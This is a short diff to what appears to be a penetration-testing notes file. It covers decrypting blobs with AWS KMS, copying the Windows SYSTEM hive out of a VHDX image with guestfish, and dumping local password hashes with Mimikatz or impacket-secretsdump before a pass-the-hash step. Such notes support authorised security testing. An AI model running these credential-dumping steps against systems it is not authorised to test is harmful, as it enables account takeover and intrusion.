@@ -70,7 +70,7 @@ aws kms decrypt --ciphertext-blob fileb://./encrypted.bin --key-id <key-id>
 # Decode plaintext from response:
 echo "<base64>" | base64 -d > plaintext.ps1
 
-# Verify KMS format: file <blob> → "Windows Precompiled iNF"
+# file <blob>: "ASCII text" means base64, decode it first; raw ciphertext has no dependable magic
 # Test encryption:
 echo test | aws kms encrypt --key-id <key-id> --plaintext fileb:///dev/stdin
 ```
@@ -124,7 +124,7 @@ guestfish -a file.vhdx
 ><fs> copy-out /Windows/System32/config/SYSTEM /root/
 ```
 
-**Hash extraction**: use **Mimikatz from Windows** (`lsadump::sam /system:... /sam:...`). `samdump2` on Linux returns null hashes for EC2 Windows instances.
+**Hash extraction**: use **Mimikatz from Windows** (`lsadump::sam /system:... /sam:...`) or `impacket-secretsdump -sam SAM -system SYSTEM LOCAL`. `samdump2` returns blank hashes on Windows 10 1607+ / Server 2016+ (AES-encrypted SAM; samdump2 only handles RC4).
 
 **Pass-the-hash after extraction:**
 ```bash
